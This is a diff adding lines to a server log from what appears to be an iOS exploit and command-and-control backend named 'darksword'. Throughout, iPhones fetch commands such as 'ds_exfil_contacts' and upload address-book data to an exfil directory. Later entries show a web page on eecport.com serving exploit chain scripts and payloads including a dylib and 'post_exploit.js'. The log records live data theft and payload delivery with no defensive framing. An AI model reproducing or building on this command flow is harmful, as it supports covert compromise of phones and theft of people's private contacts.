+[2026-12-28 05:20:59] [EXFIL] ios-c5d856ec0e072892e321d8c23860750e | contacts | /private/var/mobile/Library/AddressBook/AddressBook.sqlitedb -> /opt/darksword/backend/exfil/ios-c5d856ec0e072892e321d8c23860750e_contacts_20261228_052059.vcf (114 bytes)
+[2026-12-28 05:20:59] [REQUEST] "POST /upload HTTP/1.1" 200 -
+[2026-12-28 05:20:59] POST /cmd_result from 127.0.0.1 (73 bytes) (device: ios-c5d856ec0e072892e321d8c23860750e)
+[2026-12-28 05:20:59] [CMD-RESULT] cmd_id=10 device=ios-c5d856ec0e072892e321d8c23860750e cmd=ds_exfil_contacts -> status=completed out_len=26 dur=0.1s preview=uploaded contacts: 2 items
+[2026-12-28 05:20:59] [CMD-EXFIL] ios-c5d856ec0e072892e321d8c23860750e | cmd=ds_exfil_contacts | cat=contacts -> /opt/darksword/backend/exfil/ios-c5d856ec0e072892e321d8c23860750e_contacts_20261228_052059_767.vcf (26 bytes)
+[2026-12-28 05:20:59] [REQUEST] "POST /cmd_result?id=10&device_uuid=ios-c5d856ec0e072892e321d8c23860750e HTTP/1.1" 200 -
+[2026-12-28 05:21:00] POST /report from 127.0.0.1 (146 bytes) (device: ios-feaa5f571d15486ef8ca26ab9673be16)
+[2026-12-28 05:21:00] [REQUEST] "POST /report HTTP/1.1" 200 -
+[2026-12-28 05:21:01] GET /cmd?device_uuid=ios-feaa5f571d15486ef8ca26ab9673be16 from 127.0.0.1 (device: ios-feaa5f571d15486ef8ca26ab9673be16)
+[2026-12-28 05:21:01] [CMD-QUERY] device=ios-feaa5f571d15486ef8ca26ab9673be16 ua_type=Safari ua=Mozilla/5.0 (iPhone; CPU iPhone OS 15_6 like Mac OS X) Apple
+[2026-12-28 05:21:01] [CMD-SAFARI-FILTER] ios-feaa5f571d15486ef8ca26ab9673be16: UA='Mozilla/5.0 (iPhone; CPU iPhone OS 15_6 like Mac OS X) AppleWebKit/605.1.15 (KHT' orig=[(11, 'ds_info', 'pending')] filtered=[(11, 'ds_info')]
+[2026-12-28 05:21:01] [CMD-PICKUP] ios-feaa5f571d15486ef8ca26ab9673be16: dispatched 1 commands [Safari=True] — ids=[11] cmds=['ds_info']
+[2026-12-28 05:21:01] [REQUEST] "GET /cmd?device_uuid=ios-feaa5f571d15486ef8ca26ab9673be16 HTTP/1.1" 200 -
+[2026-12-28 05:21:01] POST /cmd_result from 127.0.0.1 (206 bytes) (device: ios-feaa5f571d15486ef8ca26ab9673be16)
+[2026-12-28 05:21:01] [CMD-RESULT] cmd_id=11 device=ios-feaa5f571d15486ef8ca26ab9673be16 cmd=ds_info -> status=completed out_len=143 dur=0.1s preview={"platform": "iPhone", "device_uuid": "ios-feaa5f571d15486ef8ca26ab9673be16", "i
+[2026-12-28 05:21:01] [CMD-EXFIL] ios-feaa5f571d15486ef8ca26ab9673be16 | cmd=ds_info | cat=device -> /opt/darksword/backend/exfil/ios-feaa5f571d15486ef8ca26ab9673be16_device_20261228_052101_937.json (143 bytes)
+[2026-12-28 05:21:01] [REQUEST] "POST /cmd_result?id=11&device_uuid=ios-feaa5f571d15486ef8ca26ab9673be16 HTTP/1.1" 200 -
+[2026-12-28 05:21:02] GET /cmd?device_uuid=ios-feaa5f571d15486ef8ca26ab9673be16 from 127.0.0.1 (device: ios-feaa5f571d15486ef8ca26ab9673be16)
+[2026-12-28 05:21:02] [CMD-QUERY] device=ios-feaa5f571d15486ef8ca26ab9673be16 ua_type=Safari ua=Mozilla/5.0 (iPhone; CPU iPhone OS 15_6 like Mac OS X) Apple
+[2026-12-28 05:21:02] [CMD-SAFARI-FILTER] ios-feaa5f571d15486ef8ca26ab9673be16: UA='Mozilla/5.0 (iPhone; CPU iPhone OS 15_6 like Mac OS X) AppleWebKit/605.1.15 (KHT' orig=[(12, 'ds_exfil_contacts', 'pending')] filtered=[(12, 'ds_exfil_contacts')]
+[2026-12-28 05:21:02] [CMD-PICKUP] ios-feaa5f571d15486ef8ca26ab9673be16: dispatched 1 commands [Safari=True] — ids=[12] cmds=['ds_exfil_contacts']
+[2026-12-28 05:21:02] [REQUEST] "GET /cmd?device_uuid=ios-feaa5f571d15486ef8ca26ab9673be16 HTTP/1.1" 200 -
+[2026-12-28 05:21:02] POST /upload from 127.0.0.1 (341 bytes) (device: ios-feaa5f571d15486ef8ca26ab9673be16)
+[2026-12-28 05:21:02] [EXFIL] ios-feaa5f571d15486ef8ca26ab9673be16 | contacts | /private/var/mobile/Library/AddressBook/AddressBook.sqlitedb -> /opt/darksword/backend/exfil/ios-feaa5f571d15486ef8ca26ab9673be16_contacts_20261228_052102.vcf (114 bytes)
+[2026-12-28 05:21:02] [REQUEST] "POST /upload HTTP/1.1" 200 -
+[2026-12-28 05:21:02] POST /cmd_result from 127.0.0.1 (73 bytes) (device: ios-feaa5f571d15486ef8ca26ab9673be16)
+[2026-12-28 05:21:02] [CMD-RESULT] cmd_id=12 device=ios-feaa5f571d15486ef8ca26ab9673be16 cmd=ds_exfil_contacts -> status=completed out_len=26 dur=0.1s preview=uploaded contacts: 2 items
+[2026-12-28 05:21:02] [CMD-EXFIL] ios-feaa5f571d15486ef8ca26ab9673be16 | cmd=ds_exfil_contacts | cat=contacts -> /opt/darksword/backend/exfil/ios-feaa5f571d15486ef8ca26ab9673be16_contacts_20261228_052102_602.vcf (26 bytes)
+[2026-12-28 05:21:02] [REQUEST] "POST /cmd_result?id=12&device_uuid=ios-feaa5f571d15486ef8ca26ab9673be16 HTTP/1.1" 200 -
+[2026-12-28 05:21:03] POST /report from 127.0.0.1 (146 bytes) (device: ios-73bd4462d8e6f289f94901ed50fa1c3b)
+[2026-12-28 05:21:03] [REQUEST] "POST /report HTTP/1.1" 200 -
+[2026-12-28 05:21:04] GET /cmd?device_uuid=ios-73bd4462d8e6f289f94901ed50fa1c3b from 127.0.0.1 (device: ios-73bd4462d8e6f289f94901ed50fa1c3b)
+[2026-12-28 05:21:04] [CMD-QUERY] device=ios-73bd4462d8e6f289f94901ed50fa1c3b ua_type=Safari ua=Mozilla/5.0 (iPhone; CPU iPhone OS 16_2 like Mac OS X) Apple
+[2026-12-28 05:21:04] [CMD-SAFARI-FILTER] ios-73bd4462d8e6f289f94901ed50fa1c3b: UA='Mozilla/5.0 (iPhone; CPU iPhone OS 16_2 like Mac OS X) AppleWebKit/605.1.15 (KHT' orig=[(13, 'ds_info', 'pending')] filtered=[(13, 'ds_info')]
+[2026-12-28 05:21:04] [CMD-PICKUP] ios-73bd4462d8e6f289f94901ed50fa1c3b: dispatched 1 commands [Safari=True] — ids=[13] cmds=['ds_info']
+[2026-12-28 05:21:04] [REQUEST] "GET /cmd?device_uuid=ios-73bd4462d8e6f289f94901ed50fa1c3b HTTP/1.1" 200 -
+[2026-12-28 05:21:04] POST /cmd_result from 127.0.0.1 (206 bytes) (device: ios-73bd4462d8e6f289f94901ed50fa1c3b)
+[2026-12-28 05:21:04] [CMD-RESULT] cmd_id=13 device=ios-73bd4462d8e6f289f94901ed50fa1c3b cmd=ds_info -> status=completed out_len=143 dur=0.1s preview={"platform": "iPhone", "device_uuid": "ios-73bd4462d8e6f289f94901ed50fa1c3b", "i
+[2026-12-28 05:21:04] [CMD-EXFIL] ios-73bd4462d8e6f289f94901ed50fa1c3b | cmd=ds_info | cat=device -> /opt/darksword/backend/exfil/ios-73bd4462d8e6f289f94901ed50fa1c3b_device_20261228_052104_756.json (143 bytes)
+[2026-12-28 05:21:04] [REQUEST] "POST /cmd_result?id=13&device_uuid=ios-73bd4462d8e6f289f94901ed50fa1c3b HTTP/1.1" 200 -
+[2026-12-28 05:21:05] GET /cmd?device_uuid=ios-73bd4462d8e6f289f94901ed50fa1c3b from 127.0.0.1 (device: ios-73bd4462d8e6f289f94901ed50fa1c3b)
+[2026-12-28 05:21:05] [CMD-QUERY] device=ios-73bd4462d8e6f289f94901ed50fa1c3b ua_type=Safari ua=Mozilla/5.0 (iPhone; CPU iPhone OS 16_2 like Mac OS X) Apple
+[2026-12-28 05:21:05] [CMD-SAFARI-FILTER] ios-73bd4462d8e6f289f94901ed50fa1c3b: UA='Mozilla/5.0 (iPhone; CPU iPhone OS 16_2 like Mac OS X) AppleWebKit/605.1.15 (KHT' orig=[(14, 'ds_exfil_contacts', 'pending')] filtered=[(14, 'ds_exfil_contacts')]
+[2026-12-28 05:21:05] [CMD-PICKUP] ios-73bd4462d8e6f289f94901ed50fa1c3b: dispatched 1 commands [Safari=True] — ids=[14] cmds=['ds_exfil_contacts']
+[2026-12-28 05:21:05] [REQUEST] "GET /cmd?device_uuid=ios-73bd4462d8e6f289f94901ed50fa1c3b HTTP/1.1" 200 -
+[2026-12-28 05:21:05] POST /upload from 127.0.0.1 (341 bytes) (device: ios-73bd4462d8e6f289f94901ed50fa1c3b)
+[2026-12-28 05:21:05] [EXFIL] ios-73bd4462d8e6f289f94901ed50fa1c3b | contacts | /private/var/mobile/Library/AddressBook/AddressBook.sqlitedb -> /opt/darksword/backend/exfil/ios-73bd4462d8e6f289f94901ed50fa1c3b_contacts_20261228_052105.vcf (114 bytes)
+[2026-12-28 05:21:05] [REQUEST] "POST /upload HTTP/1.1" 200 -
+[2026-12-28 05:21:05] POST /cmd_result from 127.0.0.1 (73 bytes) (device: ios-73bd4462d8e6f289f94901ed50fa1c3b)
+[2026-12-28 05:21:05] [CMD-RESULT] cmd_id=14 device=ios-73bd4462d8e6f289f94901ed50fa1c3b cmd=ds_exfil_contacts -> status=completed out_len=26 dur=0.1s preview=uploaded contacts: 2 items
+[2026-12-28 05:21:05] [CMD-EXFIL] ios-73bd4462d8e6f289f94901ed50fa1c3b | cmd=ds_exfil_contacts | cat=contacts -> /opt/darksword/backend/exfil/ios-73bd4462d8e6f289f94901ed50fa1c3b_contacts_20261228_052105_417.vcf (26 bytes)
+[2026-12-28 05:21:05] [REQUEST] "POST /cmd_result?id=14&device_uuid=ios-73bd4462d8e6f289f94901ed50fa1c3b HTTP/1.1" 200 -
+[2026-12-28 05:21:06] POST /report from 127.0.0.1 (146 bytes) (device: ios-c2fdf9254db78a6643a42d3dd3dba37f)
+[2026-12-28 05:21:06] [REQUEST] "POST /report HTTP/1.1" 200 -
+[2026-12-28 05:21:07] GET /cmd?device_uuid=ios-c2fdf9254db78a6643a42d3dd3dba37f from 127.0.0.1 (device: ios-c2fdf9254db78a6643a42d3dd3dba37f)
+[2026-12-28 05:21:07] [CMD-QUERY] device=ios-c2fdf9254db78a6643a42d3dd3dba37f ua_type=Safari ua=Mozilla/5.0 (iPhone; CPU iPhone OS 16_6 like Mac OS X) Apple
+[2026-12-28 05:21:07] [CMD-SAFARI-FILTER] ios-c2fdf9254db78a6643a42d3dd3dba37f: UA='Mozilla/5.0 (iPhone; CPU iPhone OS 16_6 like Mac OS X) AppleWebKit/605.1.15 (KHT' orig=[(15, 'ds_info', 'pending')] filtered=[(15, 'ds_info')]
+[2026-12-28 05:21:07] [CMD-PICKUP] ios-c2fdf9254db78a6643a42d3dd3dba37f: dispatched 1 commands [Safari=True] — ids=[15] cmds=['ds_info']
+[2026-12-28 05:21:07] [REQUEST] "GET /cmd?device_uuid=ios-c2fdf9254db78a6643a42d3dd3dba37f HTTP/1.1" 200 -
+[2026-12-28 05:21:07] POST /cmd_result from 127.0.0.1 (206 bytes) (device: ios-c2fdf9254db78a6643a42d3dd3dba37f)
+[2026-12-28 05:21:07] [CMD-RESULT] cmd_id=15 device=ios-c2fdf9254db78a6643a42d3dd3dba37f cmd=ds_info -> status=completed out_len=143 dur=0.1s preview={"platform": "iPhone", "device_uuid": "ios-c2fdf9254db78a6643a42d3dd3dba37f", "i
+[2026-12-28 05:21:07] [CMD-EXFIL] ios-c2fdf9254db78a6643a42d3dd3dba37f | cmd=ds_info | cat=device -> /opt/darksword/backend/exfil/ios-c2fdf9254db78a6643a42d3dd3dba37f_device_20261228_052107_574.json (143 bytes)
+[2026-12-28 05:21:07] [REQUEST] "POST /cmd_result?id=15&device_uuid=ios-c2fdf9254db78a6643a42d3dd3dba37f HTTP/1.1" 200 -
+[2026-12-28 05:21:08] GET /cmd?device_uuid=ios-c2fdf9254db78a6643a42d3dd3dba37f from 127.0.0.1 (device: ios-c2fdf9254db78a6643a42d3dd3dba37f)
+[2026-12-28 05:21:08] [CMD-QUERY] device=ios-c2fdf9254db78a6643a42d3dd3dba37f ua_type=Safari ua=Mozilla/5.0 (iPhone; CPU iPhone OS 16_6 like Mac OS X) Apple
+[2026-12-28 05:21:08] [CMD-SAFARI-FILTER] ios-c2fdf9254db78a6643a42d3dd3dba37f: UA='Mozilla/5.0 (iPhone; CPU iPhone OS 16_6 like Mac OS X) AppleWebKit/605.1.15 (KHT' orig=[(16, 'ds_exfil_contacts', 'pending')] filtered=[(16, 'ds_exfil_contacts')]
+[2026-12-28 05:21:08] [CMD-PICKUP] ios-c2fdf9254db78a6643a42d3dd3dba37f: dispatched 1 commands [Safari=True] — ids=[16] cmds=['ds_exfil_contacts']
+[2026-12-28 05:21:08] [REQUEST] "GET /cmd?device_uuid=ios-c2fdf9254db78a6643a42d3dd3dba37f HTTP/1.1" 200 -
+[2026-12-28 05:21:08] POST /upload from 127.0.0.1 (341 bytes) (device: ios-c2fdf9254db78a6643a42d3dd3dba37f)
+[2026-12-28 05:21:08] [EXFIL] ios-c2fdf9254db78a6643a42d3dd3dba37f | contacts | /private/var/mobile/Library/AddressBook/AddressBook.sqlitedb -> /opt/darksword/backend/exfil/ios-c2fdf9254db78a6643a42d3dd3dba37f_contacts_20261228_052108.vcf (114 bytes)
+[2026-12-28 05:21:08] [REQUEST] "POST /upload HTTP/1.1" 200 -
+[2026-12-28 05:21:08] POST /cmd_result from 127.0.0.1 (73 bytes) (device: ios-c2fdf9254db78a6643a42d3dd3dba37f)
+[2026-12-28 05:21:08] [CMD-RESULT] cmd_id=16 device=ios-c2fdf9254db78a6643a42d3dd3dba37f cmd=ds_exfil_contacts -> status=completed out_len=26 dur=0.1s preview=uploaded contacts: 2 items
+[2026-12-28 05:21:08] [CMD-EXFIL] ios-c2fdf9254db78a6643a42d3dd3dba37f | cmd=ds_exfil_contacts | cat=contacts -> /opt/darksword/backend/exfil/ios-c2fdf9254db78a6643a42d3dd3dba37f_contacts_20261228_052108_247.vcf (26 bytes)
+[2026-12-28 05:21:08] [REQUEST] "POST /cmd_result?id=16&device_uuid=ios-c2fdf9254db78a6643a42d3dd3dba37f HTTP/1.1" 200 -
+[2026-12-28 05:21:09] POST /report from 127.0.0.1 (146 bytes) (device: ios-f820e4c83391f99c48d910f31d6e16fb)
+[2026-12-28 05:21:09] [REQUEST] "POST /report HTTP/1.1" 200 -
+[2026-12-28 05:21:10] GET /cmd?device_uuid=ios-f820e4c83391f99c48d910f31d6e16fb from 127.0.0.1 (device: ios-f820e4c83391f99c48d910f31d6e16fb)
+[2026-12-28 05:21:10] [CMD-QUERY] device=ios-f820e4c83391f99c48d910f31d6e16fb ua_type=Safari ua=Mozilla/5.0 (iPhone; CPU iPhone OS 17_2 like Mac OS X) Apple
+[2026-12-28 05:21:10] [CMD-SAFARI-FILTER] ios-f820e4c83391f99c48d910f31d6e16fb: UA='Mozilla/5.0 (iPhone; CPU iPhone OS 17_2 like Mac OS X) AppleWebKit/605.1.15 (KHT' orig=[(17, 'ds_info', 'pending')] filtered=[(17, 'ds_info')]
+[2026-12-28 05:21:10] [CMD-PICKUP] ios-f820e4c83391f99c48d910f31d6e16fb: dispatched 1 commands [Safari=True] — ids=[17] cmds=['ds_info']
+[2026-12-28 05:21:10] [REQUEST] "GET /cmd?device_uuid=ios-f820e4c83391f99c48d910f31d6e16fb HTTP/1.1" 200 -
+[2026-12-28 05:21:10] POST /cmd_result from 127.0.0.1 (206 bytes) (device: ios-f820e4c83391f99c48d910f31d6e16fb)
+[2026-12-28 05:21:10] [CMD-RESULT] cmd_id=17 device=ios-f820e4c83391f99c48d910f31d6e16fb cmd=ds_info -> status=completed out_len=143 dur=0.1s preview={"platform": "iPhone", "device_uuid": "ios-f820e4c83391f99c48d910f31d6e16fb", "i
+[2026-12-28 05:21:10] [CMD-EXFIL] ios-f820e4c83391f99c48d910f31d6e16fb | cmd=ds_info | cat=device -> /opt/darksword/backend/exfil/ios-f820e4c83391f99c48d910f31d6e16fb_device_20261228_052110_409.json (143 bytes)
+[2026-12-28 05:21:10] [REQUEST] "POST /cmd_result?id=17&device_uuid=ios-f820e4c83391f99c48d910f31d6e16fb HTTP/1.1" 200 -
+[2026-12-28 05:21:10] GET /cmd?device_uuid=ios-f820e4c83391f99c48d910f31d6e16fb from 127.0.0.1 (device: ios-f820e4c83391f99c48d910f31d6e16fb)
+[2026-12-28 05:21:10] [CMD-QUERY] device=ios-f820e4c83391f99c48d910f31d6e16fb ua_type=Safari ua=Mozilla/5.0 (iPhone; CPU iPhone OS 17_2 like Mac OS X) Apple
+[2026-12-28 05:21:10] [CMD-SAFARI-FILTER] ios-f820e4c83391f99c48d910f31d6e16fb: UA='Mozilla/5.0 (iPhone; CPU iPhone OS 17_2 like Mac OS X) AppleWebKit/605.1.15 (KHT' orig=[(18, 'ds_exfil_contacts', 'pending')] filtered=[(18, 'ds_exfil_contacts')]
+[2026-12-28 05:21:10] [CMD-PICKUP] ios-f820e4c83391f99c48d910f31d6e16fb: dispatched 1 commands [Safari=True] — ids=[18] cmds=['ds_exfil_contacts']
+[2026-12-28 05:21:10] [REQUEST] "GET /cmd?device_uuid=ios-f820e4c83391f99c48d910f31d6e16fb HTTP/1.1" 200 -
+[2026-12-28 05:21:11] POST /upload from 127.0.0.1 (341 bytes) (device: ios-f820e4c83391f99c48d910f31d6e16fb)
+[2026-12-28 05:21:11] [EXFIL] ios-f820e4c83391f99c48d910f31d6e16fb | contacts | /private/var/mobile/Library/AddressBook/AddressBook.sqlitedb -> /opt/darksword/backend/exfil/ios-f820e4c83391f99c48d910f31d6e16fb_contacts_20261228_052111.vcf (114 bytes)
+[2026-12-28 05:21:11] [REQUEST] "POST /upload HTTP/1.1" 200 -
+[2026-12-28 05:21:11] POST /cmd_result from 127.0.0.1 (73 bytes) (device: ios-f820e4c83391f99c48d910f31d6e16fb)
+[2026-12-28 05:21:11] [CMD-RESULT] cmd_id=18 device=ios-f820e4c83391f99c48d910f31d6e16fb cmd=ds_exfil_contacts -> status=completed out_len=26 dur=0.1s preview=uploaded contacts: 2 items
+[2026-12-28 05:21:11] [CMD-EXFIL] ios-f820e4c83391f99c48d910f31d6e16fb | cmd=ds_exfil_contacts | cat=contacts -> /opt/darksword/backend/exfil/ios-f820e4c83391f99c48d910f31d6e16fb_contacts_20261228_052111_073.vcf (26 bytes)
+[2026-12-28 05:21:11] [REQUEST] "POST /cmd_result?id=18&device_uuid=ios-f820e4c83391f99c48d910f31d6e16fb HTTP/1.1" 200 -
+[2026-12-28 05:22:06] POST /report from 127.0.0.1 (137 bytes) (device: ios-d1c56129c7f7fa2dcf3bcc1180efa686)
+[2026-12-28 05:22:06] [REQUEST] "POST /report HTTP/1.1" 200 -
+[2026-12-28 05:35:16] GET /ch/lc01 from 127.0.0.1 (device: dev-e2cb94f3e5f0a6bc20bbb7c8)
+[2026-12-28 05:35:16] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:35:17] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:35:17] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:35:17] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:35:17] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:35:17] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:35:18] [IOS-LOG][BOOT] [BOOT] chain=unknown ver= ch=- path=/group.html
+[2026-12-28 05:35:18] POST /api/exploit-logs from 127.0.0.1 (145 bytes) (device: DEVE2CB94F3E5F0A6BC20BBB7C8) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:35:18] [EXPLOIT-LOGS] saved 1 lines | device_uuid=DEVE2CB94F3E5F0A6BC20BBB7C8 | received=1
+[2026-12-28 05:35:18] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:35:18] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:35:18] POST /report from 127.0.0.1 (315 bytes) (device: dev-e2cb94f3e5f0a6bc20bbb7c8) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:35:18] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:35:19] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:35:19] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:39:01] GET /ch/lc01 from 127.0.0.1 (device: ios-847a8dfd9d245b938c91804df492bf73)
+[2026-12-28 05:39:01] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:39:48] [PORT-80] Bind failed: [Errno 98] Address already in use
+[2026-12-28 05:39:48] Exploit server started on http://127.0.0.1:7070 | DB=True
+[2026-12-28 05:39:48] Payloads: /opt/darksword/backend/chains
+[2026-12-28 05:39:48] Exfil dir: /opt/darksword/backend/exfil
+[2026-12-28 05:39:48] Log file: /opt/darksword/backend/logs/server.log
+[2026-12-28 05:40:02] [PORT-80] Bind failed: [Errno 98] Address already in use
+[2026-12-28 05:40:02] Exploit server started on http://127.0.0.1:7070 | DB=True
+[2026-12-28 05:40:02] Payloads: /opt/darksword/backend/chains
+[2026-12-28 05:40:02] Exfil dir: /opt/darksword/backend/exfil
+[2026-12-28 05:40:02] Log file: /opt/darksword/backend/logs/server.log
+[2026-12-28 05:42:21] GET /ch/lc01 from 32.202.60.1 (device: ios-892673b7dfa4265c339a3f199652ac33)
+[2026-12-28 05:42:21] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:55:39] GET /ch/lc01 from 2602:feda:30:ae86:2df:fcff:fed8:32ba (device: dev-e2cb94f3e5f0a6bc20bbb7c8)
+[2026-12-28 05:55:39] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 06:01:46] GET /ch/lc01 from 2602:feda:30:ae86:2df:fcff:fed8:32ba (device: dev-e2cb94f3e5f0a6bc20bbb7c8)
+[2026-12-28 06:01:46] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 06:01:47] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 06:01:47] GET /ch/lc01 from 2602:feda:30:ae86:2df:fcff:fed8:32ba (device: dev-e2cb94f3e5f0a6bc20bbb7c8)
+[2026-12-28 06:01:47] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 06:01:47] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 06:01:48] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:01:48] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:01:48] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:01:48] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:01:48] [IOS-LOG][BOOT] [BOOT] chain=unknown ver= ch=- path=/group.html
+[2026-12-28 06:01:48] POST /api/exploit-logs from 2602:feda:30:ae86:2df:fcff:fed8:32ba (145 bytes) (device: DEVE2CB94F3E5F0A6BC20BBB7C8) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 06:01:48] [EXPLOIT-LOGS] saved 1 lines | device_uuid=DEVE2CB94F3E5F0A6BC20BBB7C8 | received=1
+[2026-12-28 06:01:48] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 06:01:49] POST /report from 2602:feda:30:ae86:2df:fcff:fed8:32ba (315 bytes) (device: dev-e2cb94f3e5f0a6bc20bbb7c8) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 06:01:49] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 06:01:49] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:01:49] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:01:49] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:04:25] [PORT-80] Bind failed: [Errno 98] Address already in use
+[2026-12-28 06:04:25] Exploit server started on http://127.0.0.1:7070 | DB=True
+[2026-12-28 06:04:25] Payloads: /opt/darksword/backend/chains
+[2026-12-28 06:04:25] Exfil dir: /opt/darksword/backend/exfil
+[2026-12-28 06:04:25] Log file: /opt/darksword/backend/logs/server.log
+[2026-12-28 06:04:57] GET /ch/lc01 from 32.202.60.1 (device: ios-2138fab234340892226c116a181ad586)
+[2026-12-28 06:04:57] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 06:04:58] POST /report from 32.202.60.1 (113 bytes) (device: ios-2138fab234340892226c116a181ad586)
+[2026-12-28 06:04:58] [REQUEST] "POST /report HTTP/1.1" 200 -
+[2026-12-28 06:05:12] POST /upload from 32.202.60.1 (179 bytes) (device: ios-2138fab234340892226c116a181ad586)
+[2026-12-28 06:05:12] [EXFIL] ios-2138fab234340892226c116a181ad586 | contacts | /tmp/test -> /opt/darksword/backend/exfil/ios-2138fab234340892226c116a181ad586_contacts_20261228_060512.vcf (29 bytes)
+[2026-12-28 06:05:12] [REQUEST] "POST /upload HTTP/1.1" 200 -
+[2026-12-28 06:08:08] GET /ch/lc01 from 103.152.113.33 (device: dev-e2cb94f3e5f0a6bc20bbb7c8)
+[2026-12-28 06:08:08] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 06:08:09] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 06:08:09] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:08:09] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:08:09] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:08:09] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:08:10] [IOS-LOG][BOOT] [BOOT] chain=unknown ver= ch=- path=/group.html
+[2026-12-28 06:08:10] POST /api/exploit-logs from 103.152.113.33 (145 bytes) (device: DEVE2CB94F3E5F0A6BC20BBB7C8) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 06:08:10] [EXPLOIT-LOGS] saved 1 lines | device_uuid=DEVE2CB94F3E5F0A6BC20BBB7C8 | received=1
+[2026-12-28 06:08:10] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 06:08:10] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:08:10] POST /report from 103.152.113.33 (325 bytes) (device: dev-e2cb94f3e5f0a6bc20bbb7c8) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 06:08:10] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 06:08:11] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 06:08:11] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
